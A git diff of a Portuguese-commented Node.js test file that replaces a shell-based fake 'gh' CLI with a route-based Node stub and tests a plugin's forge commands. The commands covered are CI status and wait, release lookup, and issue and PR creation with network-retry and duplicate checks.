@@ -1,23 +1,27 @@
 // Testes das bibliotecas do plugin flow. Rodar: node --test tests/
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, renameSync, rmSync, statSync, symlinkSync, writeFileSync } from "node:fs";
 import { execFileSync, spawn, spawnSync } from "node:child_process";
 import { homedir as homedirPath, tmpdir } from "node:os";
 import { join } from "node:path";
 
-import { auditCmd, cmdLine, detectPm, execCmd, installCmd, packageDirFor, runCmd } from "../plugins/flow/scripts/lib/pm.mjs";
+import { auditFindings, auditIgnoreStatus, auditScript, auditVerdict } from "../plugins/flow/scripts/lib/audit.mjs";
+import { addCmd, auditCmd, cmdLine, detectPm, dlxCmd, isWorkspaceRoot, yarnClassicAt, execCmd, installCmd, packageDirFor, runCmd, viewCmd, viewFallback } from "../plugins/flow/scripts/lib/pm.mjs";
 import { detectForge, loadContext, parseRemoteUrl } from "../plugins/flow/scripts/lib/config.mjs";
 import { issueFromBranch, journalPath, renderResume, resumeState } from "../plugins/flow/scripts/lib/resume.mjs";
 import { checkRunStatus } from "../plugins/flow/scripts/lib/forge-github.mjs";
+import { cmpSemver, pluginVersions } from "../plugins/flow/scripts/lib/findings.mjs";
+import { findMarkers, readState, sessionNotice, versionChanges } from "../plugins/flow/scripts/lib/harness-update.mjs";
 import { getForge, summarize, waitOutcome } from "../plugins/flow/scripts/lib/forge.mjs";
 import { evaluate, forgeMergeBase, repoAt, splitCommands, workspaceRoots } from "../plugins/flow/scripts/lib/guard.mjs";
 import { isHarnessScript } from "../plugins/flow/scripts/lib/autonomy.mjs";
-import { gatesStatus, headState, readGatesState, resolveGates, selectGates, writeGatesState } from "../plugins/flow/scripts/lib/gates.mjs";
+import { failureExcerpt, gatesStatus, headState, layersFindings, readGatesState, resolveGates, selectGates, writeGatesState } from "../plugins/flow/scripts/lib/gates.mjs";
 import { CHAINED, checkCommitMsg, hookLine, checkPush, hooksStatus, installHooks, parseScopes, protectedBranches } from "../plugins/flow/scripts/lib/githooks.mjs";
 import { checkDataLayer, checkFile, globToRegExp, isDataLayer } from "../plugins/flow/scripts/lib/layers.mjs";
-import { checkComponentLevels, checkNestFile, checkNextFile, checkStructure } from "../plugins/flow/scripts/lib/structure.mjs";
-import { DEV_COMMAND, devTrees, isDevCommand, isWtOnlyEnv, listeningInodes, memAvailableGiB, missingPorts, onBasePorts, portOffset, processTable, readEnv, slugify, terminate, upsertEnv, withDbName } from "../plugins/flow/scripts/lib/wt.mjs";
+import { checkComponentLevels, checkNestFile, checkNextFile, checkStructure, checkViewFiles } from "../plugins/flow/scripts/lib/structure.mjs";
+import { carryFeatureSpec } from "../plugins/flow/scripts/lib/feature-carry.mjs";
+import { composeProjectsIn, DEV_COMMAND, devTrees, isDevCommand, isWtOnlyEnv, listeningInodes, memAvailableGiB, missingPorts, onBasePorts, orphanComposeProjects, orphanVolumes, parseComposePs, portOffset, processTable, readEnv, slugify, terminate, typeFromTitle, upsertEnv, withDbName } from "../plugins/flow/scripts/lib/wt.mjs";
 
 const dir = (files) => {
   const d = mkdtempSync(join(tmpdir(), "harness-"));
@@ -52,35 +56,89 @@ test("forge issue view: corpo, labels, autor e comentários paginados", () => {
   assert.deepEqual(view("8"), { number: 8, title: "Sem corpo", state: "closed", isPr: false, url: "u8", author: null, labels: [], body: "", comments: [] });
 });
 
-// gh falso com script: grava os argumentos de cada chamada em calls.log e, enquanto houver
-// falhas programadas em fails, sai com o erro dado; depois responde o JSON de reply.json.
-function fakeGh(stderrOnFail = "dial tcp 140.82.112.3:443: i/o timeout") {
+// gh falso por rota: grava cada chamada em calls.log (e o JSON de --input em inputs.log) e responde pela
+// rota ("GET repos/…", "POST repos/…" ou, fora do `api`, os dois primeiros argumentos: "project item-add").
+// Rota sem resposta falha; { $error } sai com esse erro. `fail(n)` derruba as n próximas chamadas e
+// `failRoute(k, n)` só as da rota k, com o erro dado (padrão: de rede).
+function fakeGh(err = "dial tcp 140.82.112.3:443: i/o timeout") {
   const bin = mkdtempSync(join(tmpdir(), "forge-gh-"));
-  writeFileSync(join(bin, "fails"), "0");
-  writeFileSync(join(bin, "reply.json"), "[]");
-  writeFileSync(join(bin, "gh"), `#!/bin/sh
-printf '%s\\n' "$*" >> "${bin}/calls.log"
-n=$(cat "${bin}/fails")
-if [ "$n" -gt 0 ]; then echo $((n - 1)) > "${bin}/fails"; echo '${stderrOnFail}' >&2; exit 1; fi
-cat "${bin}/reply.json"
+  const stateFile = join(bin, "state.json");
+  writeFileSync(stateFile, JSON.stringify({ fails: 0, err, routes: {}, routeFails: {} }));
+  writeFileSync(join(bin, "gh"), `#!${process.execPath}
+const { appendFileSync, readFileSync, writeFileSync } = require("node:fs");
+const args = process.argv.slice(2);
+const call = args.join(" ");
+appendFileSync(${JSON.stringify(join(bin, "calls.log"))}, call + "\\n");
+if (args.includes("--input")) appendFileSync(${JSON.stringify(join(bin, "inputs.log"))}, JSON.stringify({ call, input: JSON.parse(readFileSync(0, "utf8")) }) + "\\n");
+const st = JSON.parse(readFileSync(${JSON.stringify(stateFile)}, "utf8"));
+let key = args.slice(0, 2).join(" ");
+if (args[0] === "api") {
+  let method = "GET", path;
+  for (let i = 1; i < args.length; i++) {
+    if (args[i] === "-X") method = args[++i];
+    else if (["--input", "--jq", "-F", "-f", "-H"].includes(args[i])) i++;
+    else path ??= args[i];
+  }
+  key = method + " " + path;
+}
+const die = (m) => { process.stderr.write(m + "\\n"); process.exit(1); };
+const save = () => writeFileSync(${JSON.stringify(stateFile)}, JSON.stringify(st));
+if (st.fails > 0) { st.fails--; save(); die(st.err); }
+if (st.routeFails[key] > 0) { st.routeFails[key]--; save(); die(st.err); }
+const r = st.routes[key];
+if (r === undefined) die("rota inesperada: " + key);
+if (r && r.$error) die(r.$error);
+process.stdout.write(typeof r === "string" ? r : JSON.stringify(r));
 `, { mode: 0o755 });
   const d = mkdtempSync(join(tmpdir(), "forge-repo-"));
   execFileSync("git", ["init", "-q", "-b", "main"], { cwd: d });
   execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
-  const forge = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "0,0,0" } });
-  const calls = () => readFileSync(join(bin, "calls.log"), "utf8").trim().split("\n");
-  return { bin, dir: d, forge, calls, fail: (n) => writeFileSync(join(bin, "fails"), String(n)), reply: (o) => writeFileSync(join(bin, "reply.json"), JSON.stringify(o)) };
+  const edit = (fn) => {
+    const st = JSON.parse(readFileSync(stateFile, "utf8"));
+    fn(st);
+    writeFileSync(stateFile, JSON.stringify(st));
+  };
+  const forgeBin = join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs");
+  const forgeEnv = (env, ...args) => spawnSync(process.execPath, [forgeBin, ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "0,0,0", ...env } });
+  const lines = (f) => (existsSync(join(bin, f)) ? readFileSync(join(bin, f), "utf8").trim().split("\n").filter(Boolean) : []);
+  return {
+    bin,
+    dir: d,
+    forgeBin,
+    forge: (...args) => forgeEnv({}, ...args),
+    forgeEnv,
+    calls: () => lines("calls.log"),
+    inputs: () => lines("inputs.log").map((l) => JSON.parse(l)),
+    clearCalls: () => writeFileSync(join(bin, "calls.log"), ""),
+    route: (key, data) => edit((st) => (st.routes[key] = data)),
+    unroute: (key) => edit((st) => delete st.routes[key]),
+    fail: (n, e) => edit((st) => ((st.fails = n), e && (st.err = e))),
+    failRoute: (key, n, e) => edit((st) => ((st.routeFails[key] = n), e && (st.err = e))),
+  };
 }
+
+const R = "repos/acme/app";
+// Checks de um PR pela REST: cabeça do PR, runs do Actions do commit, check runs e status externos.
+function ciRoutes(g, { runs = [], checks = [], statuses = [], sha = "abc123", pr = 5 } = {}) {
+  g.route(`GET ${R}/pulls/${pr}`, { number: pr, head: { sha } });
+  g.route(`GET ${R}/actions/runs?head_sha=${sha}&per_page=100&page=1`, { total_count: runs.length, workflow_runs: runs });
+  g.route(`GET ${R}/commits/${sha}/check-runs?per_page=100&page=1`, { total_count: checks.length, check_runs: checks });
+  g.route(`GET ${R}/commits/${sha}/status?per_page=100`, { state: "success", statuses });
+}
+const checkRun = (name, run, status, conclusion = null, job = 1) => ({ name, status, conclusion, details_url: `https://github.com/acme/app/actions/runs/${run}/job/${job}` });
+const onlyRest = (calls) => assert.deepEqual(calls.filter((c) => !c.startsWith("api ")), [], "só gh api (REST)");
 
 test("forge ci wait: erro de rede do gh tenta de novo e termina com o estado da CI", () => {
   const g = fakeGh();
-  g.reply({ statusCheckRollup: [{ __typename: "CheckRun", name: "test", workflowName: "CI", status: "COMPLETED", conclusion: "SUCCESS", detailsUrl: "https://github.com/acme/app/actions/runs/9/job/1" }] });
+  ciRoutes(g, { runs: [{ id: 9, name: "CI", status: "completed", conclusion: "success" }], checks: [checkRun("test", 9, "completed", "success")] });
   g.fail(2);
   const r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 0, r.stderr);
   assert.match(r.stdout, /CI: success/);
   assert.equal(r.stderr.match(/nova tentativa/g).length, 2);
-  assert.equal(g.calls().length, 3);
+  // 2 falhas + cabeça do PR, runs, check runs e status.
+  assert.equal(g.calls().length, 6);
+  onlyRest(g.calls());
   // Rede fora por mais tempo que as tentativas: falha com a mensagem original.
   g.fail(9);
   const down = g.forge("ci", "status", "5");
@@ -88,36 +146,97 @@ test("forge ci wait: erro de rede do gh tenta de novo e termina com o estado da 
   assert.match(down.stderr, /i\/o timeout/);
 });
 
-test("forge ci: job pendente em run já concluído herda a conclusão do run", () => {
-  const d = mkdtempSync(join(tmpdir(), "forge-run-"));
-  execFileSync("git", ["init", "-q", "-b", "main"], { cwd: d });
-  execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
-  const bin = mkdtempSync(join(tmpdir(), "forge-bin-"));
-  const job = (name, run, status) => ({ __typename: "CheckRun", name, workflowName: "CI", status, conclusion: "", detailsUrl: `https://github.com/acme/app/actions/runs/${run}/job/1` });
-  writeFileSync(join(bin, "pr.json"), JSON.stringify({ statusCheckRollup: [job("test", 9, "QUEUED"), job("lint", 9, "IN_PROGRESS"), job("build", 10, "QUEUED")] }));
-  writeFileSync(join(bin, "9.json"), JSON.stringify({ status: "completed", conclusion: "failure" }));
-  writeFileSync(join(bin, "10.json"), JSON.stringify({ status: "in_progress", conclusion: "" }));
-  // gh falso: pr view devolve os checks; run view <id> devolve o run (uma chamada por run).
-  writeFileSync(join(bin, "gh"), `#!/bin/sh\nprintf '%s\\n' "$*" >> "${bin}/calls.log"\n[ "$1" = pr ] && exec cat "${bin}/pr.json"\nexec cat "${bin}/$3.json"\n`, { mode: 0o755 });
-  const forge = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}` } });
-  const r = forge("ci", "status", "5", "--json");
+test("forge ci --ref e --workflow: CI de um commit (release na main), sem PR", () => {
+  const g = fakeGh();
+  const sha = "m3rg3";
+  g.route(`GET ${R}/commits/main`, { sha });
+  g.route(`GET ${R}/commits/${sha}`, { sha });
+  g.route(`GET ${R}/actions/runs?head_sha=${sha}&per_page=100&page=1`, { workflow_runs: [
+    { id: 1, name: "CI", path: ".github/workflows/ci.yml", status: "completed", conclusion: "success" },
+    { id: 2, name: "Release", path: ".github/workflows/release.yml", status: "completed", conclusion: "failure" },
+  ] });
+  g.route(`GET ${R}/commits/${sha}/check-runs?per_page=100&page=1`, { check_runs: [checkRun("test", 1, "completed", "success"), checkRun("publish", 2, "completed", "failure", 7)] });
+  g.route(`GET ${R}/commits/${sha}/status?per_page=100`, { statuses: [] });
+  g.route(`GET ${R}/check-runs/7/annotations`, []);
+
+  const all = JSON.parse(g.forge("ci", "status", "--ref", "main", "--json").stdout);
+  assert.equal(all.state, "failure");
+  assert.deepEqual(all.checks.map((c) => [c.name, c.workflow]), [["CI / test", "ci.yml"], ["Release / publish", "release.yml"]]);
+  const ci = g.forge("ci", "wait", "--ref", sha, "--workflow", "ci.yml", "--interval", "0");
+  assert.equal(ci.status, 0, ci.stderr);
+  assert.match(ci.stdout, /CI: success/);
+  const rel = g.forge("ci", "wait", "--ref", sha, "--workflow", "Release", "--interval", "0");
+  assert.equal(rel.status, 1, rel.stderr);
+  assert.match(rel.stdout, /failure Release \/ publish run=2/);
+  // Workflow sem run no commit: nada a esperar (exit 3, depois do --appear).
+  assert.equal(g.forge("ci", "wait", "--ref", sha, "--workflow", "deploy.yml", "--interval", "0", "--appear", "0").status, 3);
+  // Nenhum PR consultado; uso errado sai com 2.
+  assert.ok(!g.calls().some((c) => c.includes("/pulls")), "não lê PR");
+  assert.equal(g.forge("ci", "status", "5", "--ref", "main").status, 2);
+  assert.equal(g.forge("ci", "status", "--ref").status, 2);
+  assert.equal(g.forge("ci", "status", "--ref", "main", "--workflow").status, 2);
+  // Workflow que nem iniciou (startup_failure, sem check) em outro arquivo fica fora do filtro.
+  g.route(`GET ${R}/actions/runs?head_sha=${sha}&per_page=100&page=1`, { workflow_runs: [
+    { id: 1, name: "CI", path: ".github/workflows/ci.yml", status: "completed", conclusion: "success" },
+    { id: 3, name: "Deploy", path: ".github/workflows/deploy.yml", status: "completed", conclusion: "startup_failure" },
+  ] });
+  g.route(`GET ${R}/commits/${sha}/check-runs?per_page=100&page=1`, { check_runs: [checkRun("test", 1, "completed", "success")] });
+  assert.equal(g.forge("ci", "wait", "--ref", sha, "--workflow", "ci.yml", "--interval", "0").status, 0);
+  const dep = g.forge("ci", "wait", "--ref", sha, "--workflow", "deploy.yml", "--interval", "0", "--appear", "0");
+  assert.equal(dep.status, 4, dep.stdout + dep.stderr);
+  onlyRest(g.calls());
+});
+
+test("forge release view: release da tag; tag sem release sai com 1", () => {
+  const g = fakeGh();
+  g.route(`GET ${R}/releases/tags/v1.2.0`, { tag_name: "v1.2.0", name: "v1.2.0", html_url: "https://github.com/acme/app/releases/tag/v1.2.0", draft: false, prerelease: false, published_at: "2026-11-03T10:00:00Z", target_commitish: "main", assets: [{ name: "app.tgz" }] });
+  g.route(`GET ${R}/releases/tags/v9.9.9`, { $error: "gh: Not Found (HTTP 404)" });
+  const r = g.forge("release", "view", "v1.2.0", "--json");
   assert.equal(r.status, 0, r.stderr);
-  assert.deepEqual(JSON.parse(r.stdout).checks.map((c) => c.status), ["failure", "failure", "pending"]);
-  assert.equal(readFileSync(join(bin, "calls.log"), "utf8").match(/^run view/gm).length, 2);
+  assert.deepEqual(JSON.parse(r.stdout), { tag: "v1.2.0", name: "v1.2.0", url: "https://github.com/acme/app/releases/tag/v1.2.0", draft: false, prerelease: false, publishedAt: "2026-11-03T10:00:00Z", commit: "main", assets: ["app.tgz"] });
+  assert.match(g.forge("release", "view", "v1.2.0").stdout, /^v1\.2\.0\n {2}publicada: 2026-11-03T10:00:00Z/);
+  const none = g.forge("release", "view", "v9.9.9");
+  assert.equal(none.status, 1);
+  assert.match(none.stderr, /nenhuma release da tag v9\.9\.9/);
+  assert.equal(g.forge("release", "view").status, 2);
+  onlyRest(g.calls());
+});
+
+test("forge ci: checks pela REST, com workflow, status externo e job preso em run concluído", () => {
+  const g = fakeGh();
+  const runs = [{ id: 9, name: "CI", status: "completed", conclusion: "failure" }, { id: 10, name: "Build", status: "in_progress", conclusion: null }];
+  const checks = [checkRun("test", 9, "queued"), checkRun("lint", 9, "in_progress"), checkRun("build", 10, "queued")];
+  const statuses = [{ context: "GitGuardian Security Checks", state: "success", target_url: "https://dashboard.gitguardian.com/x" }];
+  ciRoutes(g, { runs, checks, statuses });
+  const r = g.forge("ci", "status", "5", "--json");
+  assert.equal(r.status, 0, r.stderr);
+  const out = JSON.parse(r.stdout);
+  assert.deepEqual(out.checks.map((c) => [c.name, c.status, c.runId]), [
+    ["CI / test", "failure", "9"],
+    ["CI / lint", "failure", "9"],
+    ["Build / build", "pending", "10"],
+    ["GitGuardian Security Checks", "success", null],
+  ]);
+  assert.equal(out.state, "pending");
+  onlyRest(g.calls());
   // Com o run 10 concluído, o wait termina como falha em vez de esperar o timeout.
-  writeFileSync(join(bin, "10.json"), JSON.stringify({ status: "completed", conclusion: "success" }));
-  const w = forge("ci", "wait", "5", "--interval", "0");
+  ciRoutes(g, { runs: [runs[0], { ...runs[1], status: "completed", conclusion: "success" }], checks, statuses });
+  const w = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(w.status, 1, w.stdout + w.stderr);
-  // Run inacessível: o check segue pendente e o status do PR sai mesmo assim, com aviso.
-  rmSync(join(bin, "9.json"));
-  const gone = forge("ci", "status", "5", "--json");
+  // Conclusões da REST em minúsculas e STARTUP_FAILURE como causa.
+  ciRoutes(g, { runs: [runs[0]], checks: [checkRun("a", 9, "completed", "skipped"), checkRun("b", 9, "completed", "neutral"), checkRun("c", 9, "completed", "startup_failure")] });
+  assert.deepEqual(JSON.parse(g.forge("ci", "status", "5", "--json").stdout).checks.map((c) => [c.status, c.cause ?? null]), [["skipped", null], ["success", null], ["failure", "startup_failure"]]);
+  // Runs inacessíveis: os checks saem sem o nome do workflow, com aviso, sem derrubar o status.
+  ciRoutes(g, { checks, statuses });
+  g.route(`GET ${R}/actions/runs?head_sha=abc123&per_page=100&page=1`, { $error: "HTTP 404: Not Found" });
+  const gone = g.forge("ci", "status", "5", "--json");
   assert.equal(gone.status, 0, gone.stderr);
-  assert.deepEqual(JSON.parse(gone.stdout).checks.map((c) => c.status), ["pending", "pending", "success"]);
-  assert.match(gone.stderr, /aviso: run 9/);
+  assert.deepEqual(JSON.parse(gone.stdout).checks.map((c) => [c.name, c.status]), [["test", "pending"], ["lint", "pending"], ["build", "pending"], ["GitGuardian Security Checks", "success"]]);
+  assert.match(gone.stderr, /aviso: runs do commit abc123/);
 });
 
 test("forge: erro que não é de rede (autenticação, 404) falha sem tentar de novo", () => {
-  const g = fakeGh("HTTP 401: Bad credentials (https://api.github.com/graphql)");
+  const g = fakeGh("HTTP 401: Bad credentials (https://api.github.com/user)");
   g.fail(1);
   const r = g.forge("ci", "status", "5");
   assert.equal(r.status, 1);
@@ -133,118 +252,227 @@ test("forge: erro que não é de rede (autenticação, 404) falha sem tentar de 
 });
 
 test("forge: criação com erro de rede confere se foi criada antes de repetir", () => {
-  const d = mkdtempSync(join(tmpdir(), "forge-create-"));
-  execFileSync("git", ["init", "-q", "-b", "fix/7"], { cwd: d });
-  execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
-  const bin = mkdtempSync(join(tmpdir(), "forge-bin-"));
-  // gh falso: "create" falha enquanto houver falhas programadas; "api …issues" e "pr list" leem found.json.
-  writeFileSync(join(bin, "fails"), "1");
-  writeFileSync(join(bin, "found.json"), "[]");
-  writeFileSync(join(bin, "err"), "HTTP 499: 499  (https://api.github.com/graphql)\n");
-  writeFileSync(join(bin, "gh"), `#!/bin/sh
-printf '%s\\n' "$*" >> "${bin}/calls.log"
-case "$1 $2" in
-  "api user") echo ana;;
-  "issue create"|"pr create")
-    n=$(cat "${bin}/fails")
-    if [ "$n" -gt 0 ]; then echo $((n - 1)) > "${bin}/fails"; cat "${bin}/err" >&2; exit 1; fi
-    echo "https://github.com/acme/app/$( [ "$1" = pr ] && echo pull || echo issues)/9";;
-  *) cat "${bin}/found.json";;
-esac
-`, { mode: 0o755 });
-  const forge = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "0,0" } });
-  const creates = () => readFileSync(join(bin, "calls.log"), "utf8").match(/^(issue|pr) create/gm)?.length ?? 0;
-  // 1) Não foi criada: repete e cria.
-  const a = forge("issue", "create", "--title", "Bug X", "--body", "b");
+  const g = fakeGh("HTTP 499: 499  (https://api.github.com/repos/acme/app/issues)");
+  execFileSync("git", ["checkout", "-q", "-b", "fix/7"], { cwd: g.dir });
+  const NEW_ISSUE = `POST ${R}/issues`;
+  const LOOKUP = `GET ${R}/issues?state=open&sort=created&direction=desc&per_page=20`;
+  g.route("GET user", { login: "ana" });
+  g.route(NEW_ISSUE, { number: 9, html_url: "https://github.com/acme/app/issues/9" });
+  g.route(`POST ${R}/pulls`, { number: 9, html_url: "https://github.com/acme/app/pull/9" });
+  g.route(LOOKUP, []);
+  const creates = () => g.calls().filter((c) => /^api -X POST repos\/acme\/app\/(issues|pulls) /.test(c)).length;
+  // 1) Não foi criada: repete e cria, com o assignee resolvido (@me → login).
+  g.failRoute(NEW_ISSUE, 1);
+  const a = g.forge("issue", "create", "--title", "Bug X", "--body", "b");
   assert.equal(a.status, 0, a.stderr);
   assert.match(a.stdout, /#9/);
   assert.equal(creates(), 2);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "Bug X", body: "b", assignees: ["ana"] });
   // 2) O GitHub criou apesar do 499: devolve a existente sem criar outra.
-  writeFileSync(join(bin, "fails"), "1");
   const issue = (n, extra = {}) => ({ number: n, title: "Bug X", body: "b", user: { login: "ana" }, created_at: new Date().toISOString(), html_url: `https://github.com/acme/app/issues/${n}`, ...extra });
-  writeFileSync(join(bin, "found.json"), JSON.stringify([
+  g.route(LOOKUP, [
     issue(5, { user: { login: "bia" } }), // outra pessoa
     issue(6, { body: "outro corpo" }),
     issue(7, { created_at: new Date(Date.now() - 3600e3).toISOString() }), // já existia antes
     issue(4, { pull_request: {} }),
     issue(8),
-  ]));
-  const b = forge("issue", "create", "--title", "Bug X", "--body", "b");
+  ]);
+  g.failRoute(NEW_ISSUE, 1);
+  const b = g.forge("issue", "create", "--title", "Bug X", "--body", "b");
   assert.equal(b.status, 0, b.stderr);
   assert.match(b.stdout, /#8/);
   assert.match(b.stderr, /issues\/8 já existia depois do erro de rede; reaproveitado/);
   assert.equal(creates(), 3);
   // A conferência vem antes da segunda tentativa.
-  const log = readFileSync(join(bin, "calls.log"), "utf8").trim().split("\n");
-  assert.match(log.at(-1), /^api repos\/acme\/app\/issues\?state=open/);
-  // 3) PR: procura pela branch atual.
-  writeFileSync(join(bin, "fails"), "1");
-  writeFileSync(join(bin, "found.json"), JSON.stringify([{ url: "https://github.com/acme/app/pull/12" }]));
-  const c = forge("pr", "create", "--title", "fix", "--base", "main", "--body", "b", "--skip-checks", "o teste é do retry de rede");
+  assert.equal(g.calls().at(-1), `api ${LOOKUP.slice(4)}`);
+  // 3) PR: procura pela branch atual (owner:branch) e aplica o assignee no PR achado.
+  g.route(`GET ${R}/pulls?head=acme%3Afix%2F7&base=main&state=open&per_page=1`, [{ number: 12, html_url: "https://github.com/acme/app/pull/12" }]);
+  g.route(`POST ${R}/issues/12/assignees`, {});
+  g.failRoute(`POST ${R}/pulls`, 1);
+  const c = g.forge("pr", "create", "--title", "fix", "--base", "main", "--body", "b", "--skip-checks", "o teste é do retry de rede");
   assert.equal(c.status, 0, c.stderr);
   assert.match(c.stdout, /#12/);
-  assert.match(readFileSync(join(bin, "calls.log"), "utf8"), /^pr list --repo acme\/app --head fix\/7 --base main --state open/m);
+  assert.deepEqual(g.inputs().at(-1), { call: `api -X POST ${R}/issues/12/assignees --input -`, input: { assignees: ["ana"] } });
   // 4) Falha na última tentativa (aqui, a única: sem retry), mas o GitHub criou: acha na conferência final.
-  writeFileSync(join(bin, "fails"), "1");
-  writeFileSync(join(bin, "found.json"), JSON.stringify([issue(8)]));
+  g.route(LOOKUP, [issue(8)]);
+  g.failRoute(NEW_ISSUE, 1);
   const before = creates();
-  const e = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), "issue", "create", "--title", "Bug X", "--body", "b"], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "" } });
+  const e = g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "create", "--title", "Bug X", "--body", "b");
   assert.equal(e.status, 0, e.stderr);
   assert.match(e.stdout, /#8/);
   assert.equal(creates() - before, 1);
   // 5) Esgotou sem achar: erro com a dica de conferir antes de repetir.
-  writeFileSync(join(bin, "fails"), "3");
-  writeFileSync(join(bin, "found.json"), "[]");
-  const f = forge("issue", "create", "--title", "Bug X", "--body", "b");
+  g.route(LOOKUP, []);
+  g.failRoute(NEW_ISSUE, 4);
+  const f = g.forge("issue", "create", "--title", "Bug X", "--body", "b");
   assert.notEqual(f.status, 0);
   assert.match(f.stderr, /confira se foi criado antes de repetir/);
   // 6) Erro que não é de rede: nem confere nem repete.
-  writeFileSync(join(bin, "fails"), "1");
-  writeFileSync(join(bin, "err"), "HTTP 422: Validation Failed\n");
-  const g = forge("issue", "create", "--title", "Bug X", "--body", "b");
-  assert.notEqual(g.status, 0);
-  assert.doesNotMatch(g.stderr, /confiro se foi criado/);
-  assert.equal(readFileSync(join(bin, "calls.log"), "utf8").trim().split("\n").at(-1).startsWith("issue create"), true);
+  g.failRoute(NEW_ISSUE, 1, "HTTP 422: Validation Failed");
+  const h = g.forge("issue", "create", "--title", "Bug X", "--body", "b");
+  assert.notEqual(h.status, 0);
+  assert.doesNotMatch(h.stderr, /confiro se foi criado/);
+  assert.equal(g.calls().at(-1).startsWith(`api -X POST ${R}/issues `), true);
+  onlyRest(g.calls());
 });
 
-test("forge issue create --parent: liga como sub-issue pelo id e só avisa se o vínculo falhar", () => {
-  const d = mkdtempSync(join(tmpdir(), "forge-parent-"));
-  execFileSync("git", ["init", "-q", "-b", "main"], { cwd: d });
-  execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
-  const bin = mkdtempSync(join(tmpdir(), "forge-bin-"));
-  writeFileSync(join(bin, "link"), "0");
-  writeFileSync(join(bin, "id"), "0");
-  writeFileSync(join(bin, "gh"), `#!/bin/sh
-printf '%s\\n' "$*" >> "${bin}/calls.log"
-case "$*" in
-  "issue create"*) echo "https://github.com/acme/app/issues/9";;
-  "api repos/acme/app/issues/9") [ "$(cat "${bin}/id")" = 0 ] && echo '{"number":9,"id":4242}' || { echo "HTTP 404: Not Found" >&2; exit 1; };;
-  "api -X POST"*) [ "$(cat "${bin}/link")" = 0 ] || { echo "HTTP 422: sub-issue já tem pai" >&2; exit 1; };;
-  *) echo "rota inesperada: $*" >&2; exit 1;;
-esac
-`, { mode: 0o755 });
-  const forge = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "" } });
-  const ok = forge("issue", "create", "--title", "feat(F03): fase 1/3 — dados", "--body", "Parte de #42", "--parent", "42");
+test("forge pr create: PR pela REST, com draft, head e assignee que só avisa se falhar", () => {
+  const g = fakeGh();
+  execFileSync("git", ["checkout", "-q", "-b", "feat/3"], { cwd: g.dir });
+  g.route("GET user", { login: "ana" });
+  g.route(`POST ${R}/pulls`, { number: 21, html_url: "https://github.com/acme/app/pull/21" });
+  g.route(`POST ${R}/issues/21/assignees`, {});
+  const r = g.forge("pr", "create", "--title", "feat: x", "--base", "develop", "--body", "Closes #3", "--draft", "--json", "--skip-checks", "o teste é da REST");
+  assert.equal(r.status, 0, r.stderr);
+  assert.deepEqual(JSON.parse(r.stdout), { number: 21, url: "https://github.com/acme/app/pull/21" });
+  assert.match(g.inputs()[0].input.body, /^Closes #3\n\n> Pré-checagem/);
+  assert.deepEqual(g.inputs().map((i) => (i.input.body ? { ...i.input, body: "Closes #3" } : i.input)), [{ title: "feat: x", body: "Closes #3", base: "develop", head: "feat/3", draft: true }, { assignees: ["ana"] }]);
+  g.route(`POST ${R}/issues/21/assignees`, { $error: "HTTP 403: Must have push access" });
+  const w = g.forge("pr", "create", "--title", "t", "--base", "main", "--head", "outra", "--assignee", "bia");
+  assert.equal(w.status, 0, w.stderr);
+  assert.match(w.stderr, /aviso: assignee do PR #21: .*HTTP 403/);
+  assert.equal(g.inputs().at(-2).input.head, "outra");
+  onlyRest(g.calls());
+});
+
+test("forge pr view, list, merge e close pela REST", () => {
+  const g = fakeGh();
+  const pr = (extra = {}) => ({ number: 60, html_url: "u60", state: "open", merged_at: null, head: { ref: "feat/51", sha: "s1", repo: { full_name: "acme/app" } }, base: { ref: "develop" }, mergeable: true, draft: false, title: "t", body: null, merge_commit_sha: "teste", user: { login: "ana" }, ...extra });
+  g.route(`GET ${R}/pulls/60`, pr());
+  assert.deepEqual(JSON.parse(g.forge("pr", "view", "60").stdout), { number: 60, url: "u60", state: "open", head: "feat/51", base: "develop", headSha: "s1", mergeable: true, draft: false, title: "t", body: "", mergeCommit: null });
+  g.route(`GET ${R}/pulls/61`, pr({ number: 61, state: "closed", merged_at: "2026-11-01T00:00:00Z", merge_commit_sha: "m1", mergeable: null }));
+  assert.deepEqual(Object.entries(JSON.parse(g.forge("pr", "view", "61").stdout)).filter(([k]) => ["state", "mergeable", "mergeCommit"].includes(k)), [["state", "merged"], ["mergeable", null], ["mergeCommit", "m1"]]);
+  // Pela branch: o aberto, senão o mais recente.
+  g.route(`GET ${R}/pulls?head=acme%3Afeat%2F51&state=all&per_page=10`, [{ number: 61, state: "closed" }, { number: 60, state: "open" }]);
